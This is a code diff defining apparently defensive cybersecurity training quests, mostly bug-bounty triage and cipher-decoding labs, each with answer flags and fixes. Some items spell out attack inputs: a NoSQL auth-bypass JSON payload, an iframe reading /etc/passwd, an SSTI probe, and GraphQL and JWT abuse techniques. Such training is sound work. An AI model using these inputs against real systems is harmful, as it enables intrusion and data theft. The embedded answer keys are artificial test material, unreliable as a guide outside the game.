+    '[⚡ LIVE ACTION] Inspect "grep graphql /var/log/nginx/access.log" — 500 aliased login mutations bypassed HTTP rate limits! Enforce query complexity/alias caps LIVE via "patch graphql complexity-limit"!',
+    ['fs{gql_batch_500}', 'fs{patch_gql_cost}'],
+    'Step 1: grep graphql /var/log/nginx/access.log  |  Step 2: patch graphql complexity-limit', 'patch',
+    'Enforce GraphQL alias caps, depth/cost limits, and per-resolver rate limiting.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+graphql\\s+complexity-limit$'], actionExample: 'patch graphql complexity-limit' }),
 
-  makeQuest(174, 'normal', 'Bounty Triage Ops', 'Bounty #34: NoSQL Operator Injection ($ne / $gt)',
-    'Bounty Report #B-34: Sending JSON {"user":"admin","pass":{"$ne":""}} to a MongoDB login endpoint bypasses authentication because raw req.body objects reach db.findOne(). What fix eliminates NoSQL operator injection?',
-    ['type validation', 'cast to string', 'schema validation', 'strip $', 'zod'],
-    'Enforce strict string ____ validation (e.g. typeof pass === "string" / Zod schema) so objects like {$ne:""} are rejected.', 'bounties',
-    'Strictly validate primitive scalar types (string/number) on all incoming JSON fields before passing values to NoSQL queries.'),
+  makeQuest(174, 'normal', 'Bounty Triage Ops', 'Bounty #34: Live Web Cache Deception Hunt & Fix',
+    '[⚡ LIVE ACTION] Probe "curl -i http://10.10.35.60/account/settings/avatar.css" — private HTML was cached publicly by CDN! Enforce Cache-Control: private, no-store LIVE via "patch cache no-store"!',
+    ['fs{cache_decept_3560}', 'fs{cache_decept_css}', 'fs{patch_cache_nostore}'],
+    'Step 1: curl -i http://10.10.35.60/account/settings/avatar.css  |  Step 2: patch cache no-store', 'patch',
+    'Send Cache-Control: private, no-store on authenticated routes and never cache by URL extension alone.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+cache\\s+no-store$'], actionExample: 'patch cache no-store' }),
 
-  makeQuest(175, 'normal', 'Bounty Triage Ops', 'Bounty #35: Unvalidated Webhook Signature Spoofing',
-    'Bounty Report #B-35: A payment webhook endpoint "/api/stripe-hook" marks orders paid without checking the Stripe-Signature header, letting anyone forge free orders. What cryptographic tag verifies webhook authenticity?',
-    ['hmac', 'hmac-sha256', 'signature verification'],
-    '4-letter keyed hash message authentication code (____-SHA256) verified over the raw request body.', 'bounties',
-    'Verify raw-body HMAC signatures with constant-time comparison and timestamp replay tolerance on every inbound webhook.'),
+  makeQuest(175, 'normal', 'Bounty Triage Ops', 'Bounty #35: Live JWT jku/kid Header Injection Lock',
+    '[⚡ LIVE ACTION] In "/opt/app/jwt_verify.js", untrusted jku URLs let attackers supply their own signing key! Pin local JWKS LIVE via "patch jwt ignore-jku"!',
+    ['fs{patch_jwt_nojku}'],
+    'Execute live command: patch jwt ignore-jku', 'patch',
+    'Never fetch JWT verification keys from client-controlled header URLs (jku/x5u).',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+jwt\\s+ignore-jku$'], actionExample: 'patch jwt ignore-jku' }),
 
-  makeQuest(176, 'normal', 'Bounty Triage Ops', 'Bounty #36: SSRF via PDF / Headless Chrome HTML-to-PDF',
-    'Bounty Report #B-36: An invoice generator renders user HTML inside Headless Chrome, allowing <iframe src="file:///etc/passwd"> to appear inside the downloaded PDF. What Chrome flag/network control isolates PDF workers?',
-    ['network isolation', 'disable file access', 'sandbox', 'block local file', 'egress firewall'],
-    'Run HTML-to-PDF inside an isolated _______ / container with zero internal network egress and no file:// access.', 'bounties',
-    'HTML-to-PDF renderers execute arbitrary HTML/JS — isolate them in egress-blocked, non-privileged ephemeral sandboxes.'),
+  makeQuest(176, 'normal', 'Bounty Triage Ops', 'Bounty #36: Live Hash Identification & Weak Secret Audit',
+    `[CRYPTO LAB] Audit weak password hash "${crypto.createHash('md5').update('admin123').digest('hex')}" inside TerminalDeck's offline "codec" (select Hash Verify) — submit the weak plaintext password it matches!`,
+    ['admin123'],
+    'Open "codec" -> paste hash -> click "Hash Verify" (or run hashid + test common weak passwords)!', 'codec',
+    'Unsalted MD5 weak passwords crack in milliseconds — enforce Argon2id and 16+ char random secrets.',
+    { category: 'Crypto' }),
 
   makeQuest(177, 'normal', 'Codec & Crypto Lab', 'Vigenere Cipher Decryption Lab',
-    `Codec Lab -> Intercepted insider note encrypted via Vigenere cipher with key "CYBER": "${vigenereEnc('WHITEHATDEFENSE', 'CYBER')}". Use built-in "vigenere-dec CYBER <text>" to decrypt!`,
+    `[CRYPTO LAB] Decrypt this Vigenere insider note (key "CYBER"): "${vigenereEnc('WHITEHATDEFENSE', 'CYBER')}" using "vigenere-dec CYBER <text>"!`,
     ['whitehatdefense', 'fs{whitehatdefense}'],
-    'Run built-in tool: vigenere-dec CYBER <ciphertext>', 'vigenere-dec',
-    'Polyalphabetic Vigenere ciphers defeat single-shift Caesar guessing, yet fall quickly once key length and frequency patterns are analyzed.'),
+    'Run: vigenere-dec CYBER <ciphertext>', 'vigenere-dec',
+    'Polyalphabetic Vigenere ciphers fall rapidly once key length and letter frequency are analyzed.',
+    { category: 'Crypto' }),
 
   makeQuest(178, 'normal', 'Codec & Crypto Lab', 'Repeating-Key XOR Stream Recovery',
-    `Codec Lab -> Malware config XORed with repeating ASCII key "KEY": "${xorKeyHex('FS{MULTI_XOR_OK}', 'KEY')}". Decrypt using TerminalDeck's built-in "xor KEY <hex>" command!`,
+    `[CRYPTO LAB] Malware config XORed with repeating ASCII key "KEY": "${xorKeyHex('FS{MULTI_XOR_OK}', 'KEY')}". Decrypt using "xor KEY <hex>"!`,
     ['fs{multi_xor_ok}', 'multi_xor_ok'],
-    'Run built-in tool: xor KEY <hex bytes>', 'xor',
-    'Repeating-key XOR is common in commodity malware configs and loaders; use built-in hex/ASCII XOR tooling to extract IOCs fast.'),
+    'Run: xor KEY <hex bytes>', 'xor',
+    'Repeating-key XOR is common in commodity malware configs; decode offline without leaking payloads.',
+    { category: 'Crypto' }),
 
   makeQuest(179, 'normal', 'Codec & Crypto Lab', 'ASCII Decimal Array Reconstruction',
-    'Codec Lab -> Obfuscated JavaScript String.fromCharCode() array captured in WAF alert: "70 83 123 68 69 67 95 79 75 125". Use built-in "dec2txt" to inspect the payload!',
+    '[CRYPTO LAB] Obfuscated JS String.fromCharCode() array from WAF alert: "70 83 123 68 69 67 95 79 75 125". Run "dec2txt" to inspect it!',
     ['fs{dec_ok}', 'dec_ok'],
-    'Run built-in tool: dec2txt 70 83 123 68 69 67 95 79 75 125', 'dec2txt',
-    'Attackers hide XSS and dropper strings inside decimal char-code arrays to dodge literal string rules — decode cleanly with dec2txt.'),
+    'Run: dec2txt 70 83 123 68 69 67 95 79 75 125', 'dec2txt',
+    'Attackers hide strings in decimal char-code arrays to bypass literal string filters.',
+    { category: 'Crypto' }),
 
-  makeQuest(180, 'normal', 'Codec & Crypto Lab', 'URL + Base64 Double-Decode Triage',
-    `Codec Lab -> Suspicious OAuth state parameter intercepted: "${urlEnc(b64('FS{OAUTH_CLEAN}'))}". Chain "urldec" -> "b64dec" (or "autodecode") to inspect it safely!`,
+  makeQuest(180, 'normal', 'Codec & Crypto Lab', 'URL + Base64 Double-Decode OAuth Triage',
+    `[CRYPTO LAB] Suspicious OAuth state intercepted: "${urlEnc(b64('FS{OAUTH_CLEAN}'))}". Chain "urldec" -> "b64dec" (or "autodecode")!`,
     ['fs{oauth_clean}', 'oauth_clean'],
-    'Run: urldec <str> -> b64dec <out> (or autodecode <str>)', 'urldec',
-    'OAuth state parameters frequently wrap Base64 inside URL percent-encoding; inspecting them reveals CSRF/open-redirect tampering.'),
+    'Run: autodecode <str>', 'autodecode',
+    'Unwrapping OAuth state layers reveals hidden redirect/CSRF tampering.',
+    { category: 'Crypto' }),
 
-  /* --- 10 NEW HARD CHALLENGES (181 - 190) --- */
-  makeQuest(181, 'hard', 'Bounty Triage Ops', 'Bounty #37: HTTP Request Smuggling (CL.TE Desync)',
-    'Bounty Report #B-37: A front-end proxy honors Content-Length while the back-end honors Transfer-Encoding: chunked, letting attackers smuggle a second request into another user\'s socket. What modern protocol eliminates classic HTTP/1.1 CL.TE smuggling end-to-end?',
-    ['http/2', 'http2', 'h2'],
-    'Binary framed HTTP version (HTTP/_) used end-to-end without HTTP/1.1 downgrade.', 'bounties',
-    'Use HTTP/2 end-to-end where possible, reject ambiguous requests containing both Content-Length and Transfer-Encoding, and normalize headers.'),
+  /* --- HARD BOUNTY & CRYPTO OPS (181 - 190) --- */
+  makeQuest(181, 'hard', 'Bounty Triage Ops', 'Bounty #37: Live GitHub Actions Pwn-Request Patch',
+    '[⚡ LIVE ACTION] Inspect "/opt/app/github-ci.yml" ("cat /opt/app/github-ci.yml") — pull_request_target executes untrusted fork PR code with secrets! Switch to safe read-only PR trigger LIVE via "patch ci pull_request"!',
+    ['fs{ci_pr_safe_2027}', 'fs{patch_ci_pr}'],
+    'Step 1: cat /opt/app/github-ci.yml  |  Step 2: patch ci pull_request', 'patch',
+    'Never checkout & run untrusted fork code inside a privileged pull_request_target workflow.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+ci\\s+pull_request$'], actionExample: 'patch ci pull_request' }),
 
-  makeQuest(182, 'hard', 'Bounty Triage Ops', 'Bounty #38: OAuth PKCE Missing Code-Interception Defense',
-    'Bounty Report #B-38: A mobile app uses OAuth Authorization Code flow without PKCE, allowing a rogue local app on Android/iOS to hijack the custom URI scheme callback code. What 4-letter RFC 7636 extension stops code interception?',
-    ['pkce', 's256'],
-    'Proof Key for Code Exchange (4 letters, using S256 challenge).', 'bounties',
-    'Always require OAuth 2.1 PKCE (code_challenge_method=S256) on mobile, SPA, and desktop apps to prevent authorization-code theft.'),
+  makeQuest(182, 'hard', 'Bounty Triage Ops', 'Bounty #38: Live Solidity Reentrancy CEI Patch',
+    '[⚡ LIVE ACTION] Audit "/opt/app/Vault.sol" ("cat /opt/app/Vault.sol") — withdraw() transfers ETH BEFORE zeroing balances! Apply Checks-Effects-Interactions + ReentrancyGuard LIVE via "patch solidity cei-guard"!',
+    ['fs{cei_reentrancy_guard}', 'fs{patch_sol_cei}'],
+    'Step 1: cat /opt/app/Vault.sol  |  Step 2: patch solidity cei-guard', 'patch',
+    'Updating state BEFORE external calls (Checks-Effects-Interactions) prevents smart-contract reentrancy drains.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+solidity\\s+cei-guard$'], actionExample: 'patch solidity cei-guard' }),
 
-  makeQuest(183, 'hard', 'Bounty Triage Ops', 'Bounty #39: Server-Side Template Injection (SSTI) Defense',
-    'Bounty Report #B-39: Passing user-controlled text directly into Jinja2 Template(user_input).render() lets "{{7*7}}" evaluate to 49 and escalate to RCE. How do you pass user data safely to templates?',
-    ['template variable', 'context variable', 'sandbox', 'never concatenate template', 'render_template'],
-    'Pass user strings strictly as data _______ variables (e.g. render_template("page.html", name=user_input)), never as template source!', 'bounties',
-    'Keep template syntax strictly developer-owned and bind user input exclusively as escaped context data variables.'),
+  makeQuest(183, 'hard', 'Bounty Triage Ops', 'Bounty #39: Live Android Exported Activity Lock',
+    '[⚡ LIVE ACTION] Inspect "apk-inspect fintech_lab.apk" — InternalVaultWebView sets android:exported="true"! Lock internal Android components LIVE via "patch android exported=false"!',
+    ['fs{apk_exported_false}', 'fs{patch_android_exp}'],
+    'Step 1: apk-inspect fintech_lab.apk  |  Step 2: patch android exported=false', 'apk-inspect',
+    'Set android:exported="false" on internal activities/services/providers unless explicitly required.',
+    { category: 'Mobile & Hardware', missionType: 'live-action', actionPatterns: ['^patch\\s+android\\s+exported=false$'], actionExample: 'patch android exported=false' }),
 
-  makeQuest(184, 'hard', 'Bounty Triage Ops', 'Bounty #40: Subdomain Cookie Tossing Defense',
-    'Bounty Report #B-40: A compromised blog at blog.company.dev sets a malicious session cookie scoped to Domain=.company.dev, overwriting app.company.dev\'s login session. Which 8-character cookie prefix guarantees a cookie is host-only, Secure, and Path=/?',
-    ['__host-', '__host'],
-    'Starts with two underscores: __Host- (case-sensitive prefix).', 'bounties',
-    'Prefixing critical session cookies with __Host- forces browsers to enforce Secure, Path=/, and strict host-only scoping.'),
+  makeQuest(184, 'hard', 'Bounty Triage Ops', 'Bounty #40: Live CVSS v3.1 SSRF Cloud Impact Triage',
+    '[BOUNTY LOGIC] Score a Scope-Changed Cloud SSRF leaking IAM admin tokens using "cvss AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N" and submit the exact numeric Base Score!',
+    ['10.0', '10', '10.0 critical'],
+    'Run: cvss AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N', 'cvss',
+    'Scope-Changed unauthenticated cloud credential leaks hit maximum 10.0 Critical severity.',
+    { category: 'Web' }),
 
-  makeQuest(185, 'hard', 'Bounty Triage Ops', 'Bounty #41: WebSocket Cross-Site Hijacking (CSWSH)',
-    'Bounty Report #B-41: A cookie-authenticated wss://api.app.dev/socket ignores the HTTP Upgrade Origin header, letting any malicious website open a live socket as the victim. Which header must the WebSocket server strictly allowlist on handshake?',
-    ['origin', 'origin header'],
-    '6-letter HTTP request header sent by browsers during WebSocket handshake.', 'bounties',
-    'Validate the Origin header on WebSocket upgrades AND require a short-lived anti-CSRF ticket or Bearer token.'),
+  makeQuest(185, 'hard', 'Bounty Triage Ops', 'Bounty #41: Live Database DSN Security Auditor',
+    '[CRYPTO/DB LAB] Run built-in "dbparse Host=10.10.45.80;Port=5432;Database=prod_vault;SSLMode=disable" to inspect the insecure database DSN and submit the database name reported!',
+    ['prod_vault', '10.10.45.80:5432'],
+    'Run: dbparse Host=10.10.45.80;Port=5432;Database=prod_vault;SSLMode=disable', 'dbparse',
+    'Always audit database DSNs for hardcoded credentials and enforce SSLMode=verify-full.',
+    { category: 'Web' }),
 
-  makeQuest(186, 'hard', 'Bounty Triage Ops', 'Bounty #42: ReDoS (Regular Expression DoS) Triage',
-    'Bounty Report #B-42: Submitting "aaaaaaaaaaaaaaaaaaaaaaaaa!" to an email validator using regex "^(a+)+$" freezes the single-threaded Node.js event loop at 100% CPU. Name this 5-letter denial-of-service class.',
-    ['redos', 'catastrophic backtracking'],
-    '5-letter acronym: Regular Expression Denial of Service.', 'bounties',
-    'Avoid nested quantifiers like (a+)+, bound input string length before regex checks, or use linear-time RE2 engines.'),
+  makeQuest(186, 'hard', 'Codec & Crypto Lab', 'Unknown Single-Byte XOR Auto-Scored Brute Force',
+    `[CRYPTO LAB] An obfuscated C2 config uses an UNKNOWN single-byte XOR key: "${xorHex('FS{XOR_BRUTE_256_OK}', 0x6b)}". Run built-in "xor-brute <hex>" to crack it automatically!`,
+    ['fs{xor_brute_256_ok}'],
+    'Run: xor-brute <hex bytes> — top-scored English result reveals the key & flag!', 'xor-brute',
+    'Automated 256-key frequency scoring breaks single-byte XOR payloads in milliseconds offline.',
+    { category: 'Crypto' }),
 
-  makeQuest(187, 'hard', 'Bounty Triage Ops', 'Bounty #43: Insecure Deserialization RCE (Java/Python)',
-    'Bounty Report #B-43: A Flask API loads session cookies with Python pickle.loads(), granting immediate remote code execution to anyone who modifies the cookie. What safe data-only format replaces pickle/Java ObjectInputStream?',
-    ['json', 'signed json', 'protobuf'],
-    '4-letter data-only interchange format (never deserialize untrusted pickle/YAML.load/ObjectInputStream!).', 'bounties',
-    'Never call pickle.loads(), yaml.load(), or PHP unserialize() on untrusted input — use strict JSON schemas plus HMAC signing.'),
+  makeQuest(187, 'hard', 'Codec & Crypto Lab', 'RC4 Stream Cipher Decryption Lab',
+    `[CRYPTO LAB] Legacy IoT protocol encrypted a diagnostic flag via RC4 (key "SENTINEL"): hex "${(() => { const k = Buffer.from('SENTINEL'); const S = Array.from({ length: 256 }, (_, i) => i); let j = 0; for (let i = 0; i < 256; i++) { j = (j + S[i] + k[i % k.length]) & 255; [S[i], S[j]] = [S[j], S[i]]; } let a = 0, b = 0; return Array.from(Buffer.from('FS{RC4_LEGACY_BAD}')).map((by) => { a = (a + 1) & 255; b = (b + S[a]) & 255; [S[a], S[b]] = [S[b], S[a]]; return (by ^ S[(S[a] + S[b]) & 255]).toString(16).padStart(2, '0'); }).join(' '); })()}". Decrypt offline via "rc4 SENTINEL <hex>"!`,
+    ['fs{rc4_legacy_bad}'],
+    'Run: rc4 SENTINEL <hex bytes>', 'rc4',
+    'RC4 has critical keystream biases and is prohibited in modern TLS/Wi-Fi — migrate to AES-GCM or ChaCha20-Poly1305.',
+    { category: 'Crypto' }),
 
-  makeQuest(188, 'hard', 'Bounty Triage Ops', 'Bounty #44: GraphQL Batching Brute-Force Bypass',
-    'Bounty Report #B-44: A 5-attempt/min HTTP rate limiter on /graphql is bypassed by packing 500 aliased login mutations into ONE single HTTP POST request! What GraphQL defense blocks alias/batch abuse?',
-    ['query cost', 'complexity limit', 'disable batching', 'alias limit', 'depth limit'],
-    'Enforce GraphQL _____ cost / complexity & alias count limits plus per-operation rate limiting.', 'bounties',
-    'Count rate limits per GraphQL resolver operation rather than solely per HTTP request, and cap alias count + query complexity.'),
+  makeQuest(188, 'hard', 'Codec & Crypto Lab', 'ROT18 Alphanumeric Cipher Recovery',
+    `[CRYPTO LAB] Incident ticket ID was scrambled with ROT18 (ROT13 letters + ROT5 digits): "${caesar('FS{ROT18_DEF_904}', 13).replace(/[0-9]/g, (d) => String((Number(d) + 5) % 10))}". Decode via "rot18"!`,
+    ['fs{rot18_def_904}'],
+    'Run: rot18 <ciphertext>', 'rot18',
+    'ROT18 extends ROT13 to rotate decimal digits 0-9 by 5 positions as well.',
+    { category: 'Crypto' }),
 
-  makeQuest(189, 'hard', 'Codec & Crypto Lab', 'Caesar Brute-Force Recovery (Unknown Shift)',
-    `Codec Lab -> An intercepted C2 banner was Caesar-shifted by an unknown offset: "${caesar('DEFENDTHEGRID', 19)}". Run built-in "caesar-brute ${caesar('DEFENDTHEGRID', 19)}" to spot the readable English phrase!`,
+  makeQuest(189, 'hard', 'Codec & Crypto Lab', 'Caesar Brute-Force Unknown Offset',
+    `[CRYPTO LAB] C2 banner was Caesar-shifted by an unknown offset: "${caesar('DEFENDTHEGRID', 19)}". Run "caesar-brute <ciphertext>" to spot the readable phrase!`,
     ['defendthegrid', 'fs{defendthegrid}'],
-    'Run built-in tool: caesar-brute <ciphertext> and scan all 25 shifts!', 'caesar-brute',
-    'Automated Caesar brute-forcing reveals any rotated English keyword in milliseconds without external websites.'),
+    'Run: caesar-brute <ciphertext>', 'caesar-brute',
+    'Automated Caesar brute-forcing reveals rotated indicators instantly offline.',
+    { category: 'Crypto' }),
 
-  makeQuest(190, 'hard', 'Codec & Crypto Lab', 'HMAC-SHA256 Webhook Integrity Check',
-    'Codec Lab -> Verify your understanding of webhook signing! Use TerminalDeck\'s built-in "hmac fs-key webhook-ok" tool and submit the first 8 hex characters of the computed HMAC-SHA256 digest.',
+  makeQuest(190, 'hard', 'Codec & Crypto Lab', 'HMAC-SHA256 Webhook Integrity Verification',
+    '[CRYPTO LAB] Run built-in "hmac fs-key webhook-ok" and submit the first 8 lowercase hex characters of the computed HMAC-SHA256 signature!',
     ['__HMAC_Q190__'],
-    'Run built-in tool: hmac fs-key webhook-ok -> submit first 8 hex characters!', 'hmac',
-    'Keyed HMAC-SHA256 guarantees both integrity and authenticity — unlike plain SHA-256, an attacker without the secret key cannot forge a valid tag.'),
+    'Run: hmac fs-key webhook-ok -> submit first 8 hex characters!', 'hmac',
+    'Keyed HMAC-SHA256 guarantees both integrity and authenticity against forging.',
+    { category: 'Crypto' }),
 
-  /* --- 10 NEW ELITE CHALLENGES (191 - 200) --- */
-  makeQuest(191, 'elite', 'Bounty Triage Ops', 'Bounty #45: Smart Contract Reentrancy Defense (Web3)',
-    'Bounty Report #B-45: A Solidity vault transfers ETH via call{value: bal}("") BEFORE setting balances[msg.sender] = 0, letting a malicious fallback drain the entire treasury. Name the 3-word Solidity defensive pattern (Checks-_______-Interactions).',
-    ['checks-effects-interactions', 'cei', 'reentrancyguard', 'checks effects interactions'],
-    'Update state BEFORE external calls: Checks-_______-Interactions (or ReentrancyGuard).', 'bounties',
-    'Enforcing Checks-Effects-Interactions + OpenZeppelin ReentrancyGuard eliminates classic Web3 reentrancy drains.'),
+  /* --- ELITE BOUNTY & CRYPTO BOSS OPS (191 - 200) --- */
+  makeQuest(191, 'elite', 'Codec & Crypto Lab', 'Base85 / ASCII85 Obfuscated Config Unwrap',
+    `[CRYPTO LAB] Firmware loader packed an ASCII85 string: "${(() => { const bytes = Array.from(Buffer.from('FS{ASCII85_LAB}')); let out = ''; for (let i = 0; i < bytes.length; i += 4) { const ch = bytes.slice(i, i + 4); const pad = 4 - ch.length; while (ch.length < 4) ch.push(0); let n = (((ch[0] << 24) >>> 0) + (ch[1] << 16) + (ch[2] << 8) + ch[3]) >>> 0; const arr = new Array(5); for (let j = 4; j >= 0; j--) { arr[j] = String.fromCharCode((n % 85) + 33); n = Math.floor(n / 85); } out += arr.slice(0, 5 - pad).join(''); } return out; })()}". Decode offline with "b85dec"!`,
+    ['fs{ascii85_lab}'],
+    'Run: b85dec <string>', 'b85dec',
+    'ASCII85/Base85 packs 4 bytes into 5 printable characters and appears in PDFs, PostScript, and Git patches.',
+    { category: 'Crypto' }),
 
-  makeQuest(192, 'elite', 'Bounty Triage Ops', 'Bounty #46: GitHub Actions pull_request_target Pwn Request',
-    'Bounty Report #B-46: A CI workflow uses trigger "pull_request_target" and then checks out and runs npm install on untrusted fork PR code with write GITHUB_TOKEN secrets! Which safer trigger runs fork PRs read-only without repo secrets?',
-    ['pull_request'],
-    'Standard 12-character GitHub Actions PR trigger without "_target".', 'bounties',
-    'Never checkout and execute untrusted fork code inside a privileged pull_request_target workflow; use read-only pull_request triggers.'),
+  makeQuest(192, 'elite', 'Codec & Crypto Lab', 'Base58 Wallet / Token Format Decode',
+    `[CRYPTO LAB] Forensic dump revealed a Base58-encoded tag: "${(() => { const A = '123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz'; const bs = Array.from(Buffer.from('FS{BASE58_OK}')); const digs = [0]; for (const b of bs) { let c = b; for (let j = 0; j < digs.length; j++) { c += digs[j] << 8; digs[j] = c % 58; c = Math.floor(c / 58); } while (c > 0) { digs.push(c % 58); c = Math.floor(c / 58); } } return digs.reverse().map((d) => A[d]).join(''); })()}". Decode offline via "b58dec"!`,
+    ['fs{base58_ok}'],
+    'Run: b58dec <string>', 'b58dec',
+    'Base58 drops visually ambiguous characters (0, O, I, l) and is standard across crypto addresses and keys.',
+    { category: 'Crypto' }),
 
-  makeQuest(193, 'elite', 'Bounty Triage Ops', 'Bounty #47: Android Exported Activity / ContentProvider Leak',
-    'Bounty Report #B-47: A banking Android APK sets android:exported="true" on an internal WebView activity without permission guards, letting malware apps steal auth tokens. What attribute value locks internal Android components?',
-    ['false', 'android:exported="false"', 'exported=false'],
-    'Boolean value: android:exported="_____" (plus explicit signature-level permissions).', 'bounties',
-    'Set android:exported="false" on all internal activities, services, broadcast receivers, and content providers unless explicitly required.'),
+  makeQuest(193, 'elite', 'Codec & Crypto Lab', 'Cisco Type-7 Router Password Audit',
+    '[CRYPTO LAB] Legacy router backup exposed a weak Cisco Type-7 secret: "02050D480809". Decrypt it offline via "cisco7 02050D480809" to prove why Type-7 must be replaced with Type-9 scrypt!',
+    ['cisco'],
+    'Run: cisco7 02050D480809', 'cisco7',
+    'Cisco Type-7 uses a fixed 53-byte Vigenere-XOR key table — replace it with enable algorithm-type scrypt.',
+    { category: 'Crypto' }),
 
-  makeQuest(194, 'elite', 'Bounty Triage Ops', 'Bounty #48: Cache Deception Profile Token Theft',
-    'Bounty Report #B-48: Tricking a logged-in user to visit "/account/settings/avatar.css" causes a misconfigured CDN to cache their private HTML profile page as a public static stylesheet! Name this 3-word attack (Web _____ Deception).',
-    ['web cache deception', 'cache deception'],
-    'Three words: Web _____ Deception.', 'bounties',
-    'Send Cache-Control: private, no-store on all authenticated responses and configure CDNs to respect origin Cache-Control over URL extensions.'),
+  makeQuest(194, 'elite', 'Codec & Crypto Lab', 'A1Z26 Numeric Substitution Decode',
+    '[CRYPTO LAB] Steganographic ticket note hides an A1Z26 numeric code: "23 8 9 20 5 8 1 20 4 5 22". Decode offline via "a1z26-dec"!',
+    ['whitehatdev'],
+    'Run: a1z26-dec 23 8 9 20 5 8 1 20 4 5 22', 'a1z26-dec',
+    'A1Z26 maps A=1..Z=26 and frequently appears as a layer inside multi-stage CTF puzzles.',
+    { category: 'Crypto' }),
 
-  makeQuest(195, 'elite', 'Bounty Triage Ops', 'Bounty #49: JWT jku / kid Header Injection Defense',
-    'Bounty Report #B-49: A backend fetches the public JWK key dynamically from whatever URL appears in the JWT "jku" header (or loads SQL/file paths from "kid"), letting attackers sign forged admin tokens with their own key! How do you fix jku/kid injection?',
-    ['pin jwks', 'allowlist jku', 'ignore jku', 'static key', 'validate kid'],
-    'Ignore untrusted jku URLs, pin trusted local/allowlisted JWKS endpoints, and strictly ________ kid against an allowlist.', 'bounties',
-    'Never fetch cryptographic verification keys from attacker-controlled JWT header URLs (jku/x5u) or pass kid into raw file/SQL lookups.'),
+  makeQuest(195, 'elite', 'Codec & Crypto Lab', 'Polybius 5x5 Grid Cipher Decode',
+    '[CRYPTO LAB] Legacy field dispatch uses Polybius coordinates: "13 54 12 15 42 14 15 13 25". Decode offline via "polybius-dec"!',
+    ['cyberdeck'],
+    'Run: polybius-dec 13 54 12 15 42 14 15 13 25', 'polybius-dec',
+    'Polybius squares encode letters into 2-digit row/column pairs (11..55).',
+    { category: 'Crypto' }),
 
-  makeQuest(196, 'elite', 'Bounty Triage Ops', 'Bounty #50: CVSS v3.1 Scope-Changed XSS Scoring',
-    'Bounty Report #B-50: Run TerminalDeck\'s built-in CVSS v3.1 engine on a Stored XSS affecting victim browsers ("cvss AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N"). Submit the exact numeric Base Score (e.g. 5.4).',
-    ['5.4', '5.4 medium', 'medium 5.4'],
-    'Run built-in tool: cvss AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N', 'cvss',
-    'Understanding Scope Changed (S:C) accurately distinguishes browser-impacting XSS bugs from server-only vulnerabilities during triage.'),
+  makeQuest(196, 'elite', 'Bounty Triage Ops', 'Bounty #50: CVSS v3.1 Scope-Changed Stored XSS',
+    '[BOUNTY LOGIC] Score a Stored XSS affecting victim browsers via "cvss AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N" and submit the exact numeric Base Score!',
+    ['5.4', '5.4 medium'],
+    'Run: cvss AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N', 'cvss',
+    'Scope Changed (S:C) distinguishes browser-executing XSS bugs from server-only issues accurately.',
+    { category: 'Web' }),
 
-  makeQuest(197, 'elite', 'Codec & Crypto Lab', 'Quad-Layer Cipher Boss (Base32 -> Rev -> ROT47)',
-    `Codec Lab Boss -> Intercepted vault shard layered 3 times: "${b32(rev(rot47('FS{QUAD_CODEC_BOSS}')))}". Chain b32dec -> rev -> rot47 inside TerminalDeck!`,
+  makeQuest(197, 'elite', 'Codec & Crypto Lab', 'Quad-Layer Boss (Base32 -> Rev -> ROT47)',
+    `[CRYPTO BOSS] Intercepted vault shard layered 3 times: "${b32(rev(rot47('FS{QUAD_CODEC_BOSS}')))}". Chain b32dec -> rev -> rot47!`,
     ['fs{quad_codec_boss}', 'quad_codec_boss'],
-    'Chain built-in tools: b32dec <tok> -> rev <out> -> rot47 <out>', 'b32dec',
-    'Chaining Base32, reversal, and ROT47 offline inside TerminalDeck builds real-world malware deobfuscation muscle memory.'),
+    'Chain: b32dec <tok> -> rev <out> -> rot47 <out>', 'b32dec',
+    'Chaining Base32, reversal, and ROT47 offline builds real malware deobfuscation speed.',
+    { category: 'Crypto' }),
 
   makeQuest(198, 'elite', 'Codec & Crypto Lab', 'JWT + Vigenere Multi-Stage Bounty Artifact',
-    `Elite Artifact -> JWT: "${b64url({ alg: 'EdDSA', op: 'BOUNTY-198' })}.${b64url({ sig: vigenereEnc('ZEROTRUSTBOUNTY', 'SHIELD') })}.ok". Decode JWT ("jwtdec") then run "vigenere-dec SHIELD <sig>"!`,
+    `[CRYPTO BOSS] JWT: "${b64url({ alg: 'EdDSA', op: 'BOUNTY-198' })}.${b64url({ sig: vigenereEnc('ZEROTRUSTBOUNTY', 'SHIELD') })}.ok". Run "jwtdec" then "vigenere-dec SHIELD <sig>"!`,
     ['zerotrustbounty', 'fs{zerotrustbounty}'],
-    'Run: jwtdec <jwt> -> vigenere-dec SHIELD <sig>', 'jwtdec',
-    'Combining structured token inspection with cipher analysis mimics real incident response on obfuscated C2/API payloads.'),
+    'Chain: jwtdec <jwt> -> vigenere-dec SHIELD <sig>', 'jwtdec',
+    'Combining structured token parsing with classical cipher analysis mirrors real C2 triage.',
+    { category: 'Crypto' }),
 
-  makeQuest(199, 'elite', 'Codec & Crypto Lab', 'Repeating-Key XOR + Base64 Payload Triage',
-    `Elite Artifact -> Captured hex stream XORed with key "APEX" over Base64: "${xorKeyHex(b64('FS{CRYPTO_ENGINEER}'), 'APEX')}". Chain "xor APEX <hex>" -> "b64dec <out>"!`,
+  makeQuest(199, 'elite', 'Codec & Crypto Lab', 'Repeating-Key XOR + Base64 Payload Boss',
+    `[CRYPTO BOSS] Captured hex stream XORed with key "APEX" over Base64: "${xorKeyHex(b64('FS{CRYPTO_ENGINEER}'), 'APEX')}". Chain "xor APEX <hex>" -> "b64dec <out>"!`,
     ['fs{crypto_engineer}', 'crypto_engineer'],
     'Chain: xor APEX <hex> -> b64dec <output>', 'xor',
-    'Deobfuscating multi-stage XOR + Base64 loaders cleanly offline is a core skill for malware analysts and DFIR responders.'),
